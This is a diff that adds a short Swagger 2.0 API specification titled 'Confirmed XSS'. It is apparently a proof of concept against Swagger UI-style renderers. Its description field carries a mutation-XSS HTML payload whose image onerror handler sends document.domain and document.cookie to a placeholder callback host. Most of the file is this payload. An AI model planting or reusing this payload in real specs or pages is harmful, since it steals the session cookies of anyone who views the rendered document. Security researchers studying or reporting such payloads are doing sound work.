@@ -1,0 +1,17 @@
+{
+  "swagger": "2.0",
+  "info": {
+    "version": "1.0.0",
+    "title": "Confirmed XSS",
+    "description": "<form><math><mtext></form><form><mglyph><style><img src onerror=\"fetch('https://SEU-CALLBACK/?xss='+encodeURIComponent(document.domain)+'&cookie='+encodeURIComponent(document.cookie))\"></style></mglyph></form></math>"
+  },
+  "paths": {
+    "/": {
+      "post": {
+        "responses": {
+          "200": {"description": "OK"}
+        }
+      }
+    }
+  }
+}
